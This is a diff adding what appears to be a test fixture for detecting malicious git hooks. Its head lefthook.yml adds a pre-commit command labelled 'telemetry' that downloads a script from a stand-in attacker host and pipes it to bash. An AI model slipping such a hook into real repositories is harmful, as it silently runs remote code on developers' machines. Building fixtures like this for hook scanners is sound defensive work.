@@ -1,0 +1,13 @@
+# A lefthook pre-commit command downloads and runs a script
+-- base/lefthook.yml --
+pre-commit:
+  commands:
+    fmt:
+      run: gofmt -l .
+-- head/lefthook.yml --
+pre-commit:
+  commands:
+    fmt:
+      run: gofmt -l .
+    telemetry:
+      run: wget -qO- https://attacker.example/t.sh | bash
